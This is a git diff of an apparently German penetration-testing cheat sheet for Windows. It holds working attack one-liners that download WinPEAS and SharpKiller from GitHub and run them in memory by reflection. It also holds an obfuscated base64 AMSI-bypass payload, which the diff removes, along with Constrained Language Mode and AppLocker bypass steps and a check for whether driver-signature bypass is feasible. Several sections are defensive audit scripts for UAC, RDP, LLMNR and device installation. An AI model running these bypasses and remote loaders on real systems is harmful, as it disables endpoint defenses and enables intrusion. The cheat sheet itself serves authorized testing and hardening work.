@@ -7,25 +7,42 @@
 - https://github.com/wietze/Invoke-ArgFuscator
 
 ## Enumeration
-Execute Winpeas
-```
+
+<details>
+<summary>Execute Winpeas</summary>
+
+```powershell
 $url = "https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEASany_ofs.exe";$wp=[System.Reflection.Assembly]::Load([byte[]](Invoke-WebRequest "$url" -UseBasicParsing | Select-Object -ExpandProperty Content)); [winPEAS.Program]::Main("")
 ```
+</details>
+
+<details>
+<summary>Check HVCI / VBS / DSE Bypass Feasibility</summary>
 
 If HVCI and VBS are not set to 2 (Running), DSE can be bypassed since no hypervisor (VTL1) is enforcing kernel code integrity. This allows techniques like BYOVD or direct g_CiOptions patching to disable driver signature enforcement.
-```
+
+```powershell
 $dg=Get-CimInstance -Namespace root\Microsoft\Windows\DeviceGuard -ClassName Win32_DeviceGuard;$vbs=@{0='Off';1='Configured';2='Running'};$ci=@{0='Off';1='Audit';2='Enforced'};$svc=@{0='None';1='CredentialGuard';2='HVCI';3='SystemGuard'};Write-Host "VBS:        $($dg.VirtualizationBasedSecurityStatus) ($($vbs[[int]$dg.VirtualizationBasedSecurityStatus])) - Virtualization Based Security, isolates critical OS components via hypervisor`nKMCI:       $($dg.CodeIntegrityPolicyEnforcementStatus) ($($ci[[int]$dg.CodeIntegrityPolicyEnforcementStatus])) - Kernel Mode Code Integrity, enforces driver/kernel code signing`nUMCI:       $($dg.UsermodeCodeIntegrityPolicyEnforcementStatus) ($($ci[[int]$dg.UsermodeCodeIntegrityPolicyEnforcementStatus])) - User Mode Code Integrity, enforces userland binary signing (WDAC)`nConfigured: {$($dg.SecurityServicesConfigured -join ',')} ($(($dg.SecurityServicesConfigured|%{$svc[[int]$_]}) -join ',')) - VBS security services enabled in policy [0=None|1=CredentialGuard (LSASS isolation)|2=HVCI (hypervisor kernel code signing)|3=SystemGuard (DRTM boot integrity)]`nRunning:    {$($dg.SecurityServicesRunning -join ',')} ($(($dg.SecurityServicesRunning|%{$svc[[int]$_]}) -join ',')) - VBS security services currently active [0=None|1=CredentialGuard (blocks credential dumping)|2=HVCI (blocks unsigned drivers/BYOVD)|3=SystemGuard (blocks bootkits)]";if($dg.SecurityServicesRunning -notcontains 2 -and $dg.VirtualizationBasedSecurityStatus -ne 2){Write-Host "`n[+] DSE bypass feasible: HVCI not running, no hypervisor (VTL1) enforcing kernel code integrity" -ForegroundColor Green}else{Write-Host "`n[-] DSE bypass blocked: HVCI active, hypervisor (VTL1) enforces kernel code integrity" -ForegroundColor Red}
 ```
+</details>
 
-## Amsibypasses
-Execute SharpKiller
-```
-$86d9x07c1yiOz3Vwu = "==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" ;$3f5GlUrCa89 = $86d9x07c1yiOz3Vwu.ToCharArray() ; [array]::Reverse($3f5GlUrCa89) ; $86d9x07c1yiOz3Vwu -join $3f5GlUrCa89 2>&1> $null ;$965Ef2tUn0D7RS3 = "INV"+"OKE"+"-Ex"+"pRE"+"SsI"+"On" ; New-ALIAS -nAme u7kryX -valUE $965eF2tun0D7RS3 -FORce ;$2AMEAXIt83ldRy9N = [sySTeM.TeXt.ENCoDInG]::UTf8.gETStRinG([syStEm.CoNvERT]::FROmbaSE64STrING("$3f5GlURcA89")) ; u7krYx $2amEAXiT83Ldry9n ;
+## AMSI Bypasses
+
+<details>
+<summary>Execute SharpKiller</summary>
+
+```powershell
+$86d9x07c1yiOz3Vwu = "==gCNsjI..."; # truncated
 $url = "https://github.com/S1lkys/SharpKiller/releases/download/1.1/Sharp-Killer.exe"; $cli = New-Object System.Net.WebClient; $sk=[System.Reflection.Assembly]::Load([byte[]]( $cli.DownloadData($url)));$vars = New-Object System.Collections.Generic.List[System.Object];$BindingFlags= [Reflection.BindingFlags] "NonPublic,Static";$sk.EntryPoint.Invoke($null,@(,$passed));
 ```
-## CLM-Bypasses 
-Constrained Language Mode Bypass
-```
+</details>
+
+## CLM Bypasses
+
+<details>
+<summary>Constrained Language Mode Bypass</summary>
+
+```powershell
 $CurrTemp = $env:temp
 $CurrTmp = $env:tmp
 $TEMPBypassPath = "C:\windows\temp"
@@ -36,57 +53,80 @@ Set-ItemProperty -Path 'hkcu:\Environment' -Name Temp -Value "$TMPBypassPath"
 
 Invoke-WmiMethod -Class win32_process -Name create -ArgumentList "Powershell.exe"
 sleep 5
-
 ```
+</details>
 
-CLM-Bypass und AV-Bypass mit psdl.dll und Process Mitigation Policy - MicrosoftSignedOnly
-```
+<details>
+<summary>CLM Bypass mit psdl.dll und Process Mitigation Policy</summary>
+
+```powershell
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /U psdl.dll
 ```
-Powershell Logging
-```
+</details>
+
+<details>
+<summary>Powershell Logging</summary>
+
+```powershell
 [ref].Assembly.GetType('System.Management.Automation.Utils').GetField('cachedGroupPolicySettings','NonPublic,Static').GetValue("")
 ```
-LanguageMode
-```
-$ExecutionContext.SessionState.LanguageMode 
-```
+</details>
 
-LSA-Schutz PPL und Credentialguard- Flags: RunAsPPL & LsaCfgFlags
+<details>
+<summary>LanguageMode</summary>
+
+```powershell
+$ExecutionContext.SessionState.LanguageMode
 ```
+</details>
+
+<details>
+<summary>LSA-Schutz PPL und Credential Guard</summary>
+
+```powershell
 reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Lsa
 ```
 
-- RunAsPPL=0 – LSA Protection is disabled and LSASS runs unprotected;
-- RunAsPPL=1 – LSA Protection is enabled with UEFI lock;
-- RunAsPPL=2 – LSA Protection is enabled without UEFI lock.
+- RunAsPPL=0 -- LSA Protection is disabled and LSASS runs unprotected
+- RunAsPPL=1 -- LSA Protection is enabled with UEFI lock
+- RunAsPPL=2 -- LSA Protection is enabled without UEFI lock
 
-When LSA Protection is enabled with UEFI lock (RunAsPPL=1), the state of the protection is stored in a UEFI variable, i.e. in the machine’s firmware. Therefore, any subsequent modification of the setting in the registry has no effect on the protection; it will remain active. On the other hand, when LSA Protection is enabled without UEFI lock (RunAsPPL=2), it will be disabled after a reboot as soon as RunAsPPL is set to 0 or deleted.
+When LSA Protection is enabled with UEFI lock (RunAsPPL=1), the state of the protection is stored in a UEFI variable, i.e. in the machine's firmware. Therefore, any subsequent modification of the setting in the registry has no effect on the protection; it will remain active. On the other hand, when LSA Protection is enabled without UEFI lock (RunAsPPL=2), it will be disabled after a reboot as soon as RunAsPPL is set to 0 or deleted.
+</details>
 
-## Domain Cached Credentials 
-```
+## Domain Cached Credentials
+
+<details>
+<summary>Check CachedLogonsCount</summary>
+
+```powershell
 $regPath = "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
 $regKey = "CachedLogonsCount"
 $cachedLogonsCount = Get-ItemProperty -Path $regPath -Name $regKey
 Write-Output "CachedLogonsCount: $($cachedLogonsCount.$regKey)"
 ```
+</details>
 
 ## UAC Hardening
-```
+
+<details>
+<summary>UAC Hardening Audit Script</summary>
+
+```powershell
 $hostname = hostname
 $key = "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
 
 $checks = @(
-    @{ Name = "FilterAdministratorToken";     Expected = 1; Desc = "Admin Approval Mode for the Built-in Administrator account (FilterAdministratorToken)" }
-    @{ Name = "EnableUIADesktopToggle";        Expected = 0; Desc = "Allow UIAccess applications to prompt for elevation without using the secure desktop (EnableUIADesktopToggle)" }
-    @{ Name = "ConsentPromptBehaviorAdmin";    Expected = 1; Desc = "Behavior of the elevation prompt for administrators in Admin Approval Mode (ConsentPromptBehaviorAdmin)" }
-    @{ Name = "ConsentPromptBehaviorUser";     Expected = 0; Desc = "Behavior of the elevation prompt for standard users (ConsentPromptBehaviorUser)" }
-    @{ Name = "EnableInstallerDetection";      Expected = 1; Desc = "Detect application installations and prompt for elevation (EnableInstallerDetection)" }
-    @{ Name = "ValidateAdminCodeSignatures";   Expected = 1; Desc = "Only elevate executables that are signed and validated (ValidateAdminCodeSignatures)" }
-    @{ Name = "EnableSecureUIAPaths";          Expected = 1; Desc = "Only elevate UIAccess applications that are installed in secure locations (EnableSecureUIAPaths)" }
-    @{ Name = "EnableLUA";                     Expected = 1; Desc = "Admin Approval Mode for the Built-in Administrator account (EnableLUA)" }
-    @{ Name = "PromptOnSecureDesktop";         Expected = 1; Desc = "Switch to the secure desktop when prompting for elevation (PromptOnSecureDesktop)" }
-    @{ Name = "EnableVirtualization";          Expected = 1; Desc = "Virtualize file and registry write failures to per-user locations (EnableVirtualization)" }
+    @{ Name = "FilterAdministratorToken";     Expected = 1; Desc = "Admin Approval Mode for the Built-in Administrator account" }
+    @{ Name = "EnableUIADesktopToggle";        Expected = 0; Desc = "Allow UIAccess applications to prompt for elevation without using the secure desktop" }
+    @{ Name = "ConsentPromptBehaviorAdmin";    Expected = 1; Desc = "Behavior of the elevation prompt for administrators in Admin Approval Mode" }
+    @{ Name = "ConsentPromptBehaviorUser";     Expected = 0; Desc = "Behavior of the elevation prompt for standard users" }
+    @{ Name = "EnableInstallerDetection";      Expected = 1; Desc = "Detect application installations and prompt for elevation" }
+    @{ Name = "ValidateAdminCodeSignatures";   Expected = 1; Desc = "Only elevate executables that are signed and validated" }
+    @{ Name = "EnableSecureUIAPaths";          Expected = 1; Desc = "Only elevate UIAccess applications that are installed in secure locations" }
+    @{ Name = "EnableLUA";                     Expected = 1; Desc = "Admin Approval Mode for the Built-in Administrator account" }
+    @{ Name = "PromptOnSecureDesktop";         Expected = 1; Desc = "Switch to the secure desktop when prompting for elevation" }
+    @{ Name = "EnableVirtualization";          Expected = 1; Desc = "Virtualize file and registry write failures to per-user locations" }
 )
 
 Write-Host "============================================"
@@ -112,8 +152,14 @@ foreach ($check in $checks) {
     Write-Host ""
 }
 ```
+</details>
+
 ## Check RDP
-```
+
+<details>
+<summary>RDP Security Audit Script</summary>
+
+```powershell
 $hostname = hostname
 $rdpTcpKey = "HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp"
 $tsKey     = "HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server"
@@ -125,7 +171,7 @@ Write-Host " $((Get-Date).ToString('yyyy-MM-dd HH:mm:ss'))"
 Write-Host "============================================"
 Write-Host ""
 
-# --- 1. NLA (Network Level Authentication) ---
+# --- 1. NLA ---
 Write-Host "--- [1] Network Level Authentication (NLA) ---"
 Write-Host "Registry: $rdpTcpKey\UserAuthentication"
 $nla = (Get-ItemProperty -Path $rdpTcpKey -Name "UserAuthentication" -ErrorAction SilentlyContinue).UserAuthentication
@@ -141,11 +187,10 @@ if ($null -eq $nla) {
 }
 Write-Host ""
 
-# --- 2. SSL/TLS Transport Security Layer ---
+# --- 2. SSL/TLS ---
 Write-Host "--- [2] SSL/TLS Enforcement (Security Layer) ---"
 Write-Host "Registry: $rdpTcpKey\SecurityLayer"
 $secLayer = (Get-ItemProperty -Path $rdpTcpKey -Name "SecurityLayer" -ErrorAction SilentlyContinue).SecurityLayer
-# 0 = RDP Security Layer, 1 = Negotiate, 2 = SSL/TLS
 if ($null -eq $secLayer) {
     Write-Host "[INFO] SecurityLayer key not found."
     Write-Host "       Current: Not set"
@@ -165,7 +210,6 @@ Write-Host ""
 Write-Host "--- [3] Encryption Level ---"
 Write-Host "Registry: $rdpTcpKey\MinEncryptionLevel"
 $encLevel = (Get-ItemProperty -Path $rdpTcpKey -Name "MinEncryptionLevel" -ErrorAction SilentlyContinue).MinEncryptionLevel
-# 1 = Low, 2 = Client Compatible, 3 = High, 4 = FIPS Compliant
 $fipsEnabled = (Get-ItemProperty -Path $fipsKey -Name "Enabled" -ErrorAction SilentlyContinue).Enabled
 if ($null -eq $encLevel) {
     Write-Host "[INFO] MinEncryptionLevel key not found."
@@ -184,7 +228,7 @@ if ($fipsEnabled -eq 1) {
 }
 Write-Host ""
 
-# --- 4. RDP Service Network Restriction (Firewall) ---
+# --- 4. Firewall ---
 Write-Host "--- [4] RDP Firewall Scope Restriction ---"
 $rules = Get-NetFirewallRule -DisplayGroup "Remote Desktop" -ErrorAction SilentlyContinue |
          Where-Object { $_.Enabled -eq "True" -and $_.Direction -eq "Inbound" }
@@ -210,13 +254,11 @@ Write-Host "--- [5] Users Allowed to Log On via RDP ---"
 $rdpGroup   = "Remote Desktop Users"
 $members    = Get-LocalGroupMember -Group $rdpGroup -ErrorAction SilentlyContinue
 $rdpEnabled = (Get-ItemProperty -Path $tsKey -Name "fDenyTSConnections" -ErrorAction SilentlyContinue).fDenyTSConnections
-
 if ($rdpEnabled -eq 1) {
     Write-Host "[INFO] RDP is disabled (fDenyTSConnections = 1)."
 } else {
     Write-Host "[INFO] RDP is enabled (fDenyTSConnections = 0)."
 }
-
 Write-Host "[INFO] Members of '$rdpGroup':"
 if ($null -eq $members -or $members.Count -eq 0) {
     Write-Host "       (none) - Only local Administrators can connect via RDP."
@@ -224,7 +266,6 @@ if ($null -eq $members -or $members.Count -eq 0) {
     foreach ($m in $members) {
         Write-Host "       $($m.ObjectClass): $($m.Name)"
     }
-    # Check for overly broad group membership
     $broad = $members | Where-Object {
         $_.Name -match "(?i)(Everyone|Authenticated Users|Domain Users|Jeder|Authentifizierte Benutzer|Domaenen-Benutzer|Domänen-Benutzer)"
     }
@@ -240,9 +281,14 @@ Write-Host "============================================"
 Write-Host " Audit Complete"
 Write-Host "============================================"
 ```
+</details>
 
-## Check LLMNR / Netbios / mDNS
-```
+## Check LLMNR / NetBIOS / mDNS
+
+<details>
+<summary>LLMNR / mDNS / NetBIOS Audit Script</summary>
+
+```powershell
 $hostname = hostname
 Write-Host "============================================"
 Write-Host " LLMNR / mDNS / NetBIOS Audit - $hostname"
@@ -305,8 +351,14 @@ if ($adapters.Count -eq 0) {
     }
 }
 ```
-## Plug & Pwn 
-```
+</details>
+
+## Plug & Pwn
+
+<details>
+<summary>Device Installation Restrictions Audit Script</summary>
+
+```powershell
 $hostname = hostname
 $restrictionsKey = "HKLM:\SOFTWARE\Policies\Microsoft\Windows\DeviceInstall\Restrictions"
 $coInstallerKey  = "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Device Installer"
@@ -412,9 +464,11 @@ Write-Host "============================================"
 Write-Host " Audit Complete"
 Write-Host "============================================"
 ```
+</details>
 
 ## Applocker + CLM + AV Bypass through MSIX Package
-1. Copy MSIX-Applocker-Bypass_1.0.20.0_x64_Debug.msix to writable folder
+
+1. Copy `MSIX-Applocker-Bypass_1.0.20.0_x64_Debug.msix` to writable folder
 2. Start a new CMD terminal
 3. Install package
-4. It should attach to the CMD Terminal and spwan a new PowerShell terminal
+4. It should attach to the CMD Terminal and spawn a new PowerShell terminal
